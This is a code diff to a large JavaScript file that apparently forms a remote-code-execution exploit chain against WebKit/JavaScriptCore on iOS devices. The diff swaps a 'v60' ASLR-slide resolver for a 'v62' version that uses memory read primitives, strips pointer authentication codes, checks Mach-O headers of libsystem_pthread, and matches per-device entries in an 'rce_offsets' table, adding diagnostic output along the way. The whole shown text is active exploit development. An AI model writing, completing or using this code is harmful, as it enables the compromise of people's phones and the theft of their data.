@@ -9508,35 +9508,54 @@ function _linkeditOf(base) {
             print('resolver failed, jsc=' + jsc_base.hex());
             }
 
-          /* v60-jscslide: slide is jsc_base arithmetic; _probeSlide is the gate */
+                              function __det(s, o) {
+            const ctx = _ctxOf(o) + s;
+            const out = ['ctx=0x' + ctx.toString(16)];
+            let raw = null; try { raw = read64(ctx); } catch (e) { out.push('ctxread=ERR'); return out.join(' '); }
+            out.push('raw=' + raw.hex());
+            const p = _bare(raw);
+            out.push('p=0x' + p.toString(16));
+            const lo = ctx - 0x20000000n, hi = ctx + 0x20000000n;
+            out.push('inrange=' + _inRange(p, lo, hi));
+            let len = -1; try { len = Number(read32(p - 4n)); } catch (e) { out.push('lenread=ERR'); return out.join(' '); }
+            out.push('len=' + len);
+            const want = _vtOf(o).noPAC() + s;
+            out.push('want=0x' + want.toString(16));
+            if (len > 0 && len <= 64) {
+              for (let i = 0; i < len; i++) {
+                let e; try { e = _bare(read64(p + 0x30n * BigInt(i) + 0x20n)); } catch (err) { continue; }
+                if (!_inRange(e, p - 0x10000000n, p + 0x10000000n)) continue;
+                let vt; try { vt = read64(e).noPAC(); } catch (err) { continue; }
+                if (vt === want) { out.push('HIT@' + i); return out.join(' '); }
+                if (i < 3) out.push('e' + i + '=0x' + vt.toString(16));
+              }
+            }
+            return out.join(' ');
+          }
+          /* v62-slidecheck: prove the slide on the pthread header, then detail ctx */
           if (!device_model) {
             try {
-              const __keys = Object.keys(rce_offsets).filter(function (k) { return p_deviceModel && k.indexOf(p_deviceModel + '_') === 0; });
-              const __list = __keys.length ? __keys : Object.keys(rce_offsets);
-              const __o0 = rce_offsets[__list[0]] || null;
-              print('v60: list=' + __list.length + ' anchor=' + (__o0 && __o0.jsc_base ? __o0.jsc_base.hex() : 'none'));
-              if (__o0 && __o0.jsc_base) {
-                const __s = jsc_base - __o0.jsc_base;
-                print('v60: slide=0x' + __s.toString(16) + ' align=' + ((__s & 0xfffn) === 0n) + ' jsc=0x' + jsc_base.toString(16));
-                if ((__s & 0xfffn) === 0n) {
-                  for (let __i = 0; __i < __list.length; __i++) {
-                    const __k = __list[__i];
-                    const __o = rce_offsets[__k];
-                    if (!__o || !__o.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts) continue;
-                    let __ok = false;
-                    try { __ok = _probeSlide(__s, __o); } catch (e) { __ok = false; }
-                    print('v60: ' + __k + ' gate=' + __ok);
-                    if (__ok) {
-                      device_model = __k;
-                      try { if (__o.libsystem_pthread_base) _best = __o.libsystem_pthread_base + __s; } catch (e) {}
-                      print('v60: RESOLVED ' + __k + ' slide=0x' + __s.toString(16));
-                      break;
-                    }
-                  }
-                  if (!device_model) print('v60: gate rejected every device at slide 0x' + __s.toString(16));
-                }
+              const __keys = Object.keys(rce_offsets);
+              print('v62: keys=' + __keys.length + ' jsc=0x' + jsc_base.toString(16));
+              const __hasId = (typeof _dylibId === 'function');
+              for (let __i = 0; __i < __keys.length && !device_model; __i++) {
+                const __k = __keys[__i];
+                const __o = rce_offsets[__k];
+                if (!__o || !__o.jsc_base || !__o.libsystem_pthread_base) continue;
+                const __s = jsc_base - __o.jsc_base;
+                if ((__s & 0xfffn) !== 0n) continue;
+                const __b = __o.libsystem_pthread_base + __s;
+                let __hm = -1; try { __hm = Number(read32(__b)); } catch (e) { __hm = -1; }
+                if (__hm !== 0xfeedfacf) { print('v62: ' + __k + ' slide=0x' + __s.toString(16) + ' hdr=false'); continue; }
+                let __id = null; try { if (__hasId) __id = _dylibId(__b); } catch (e) {}
+                let __le = 0n; try { __le = _linkeditOf(__b); } catch (e) {}
+                print('v62: ' + __k + ' HDR id=' + (__id || '?') + ' le=0x' + __le.toString(16) + ' want_le=0x' + (__o.pthread_linkedit + __s).toString(16) + ' ' + __det(__s, __o));
+                let __ok = false;
+                try { __ok = _probeSlide(__s, __o); } catch (e) { __ok = false; }
+                if (__ok) { device_model = __k; try { _best = __b; } catch (e) {} print('v62: RESOLVED ' + __k); }
               }
-            } catch (e) { print('v60 threw: ' + e.message); }
+              if (!device_model) print('v62: no device passed');
+            } catch (e) { print('v62 threw: ' + e.message); }
           }if (!device_model) {
 
             print('pc[0] reading ' + pthread_create.hex());
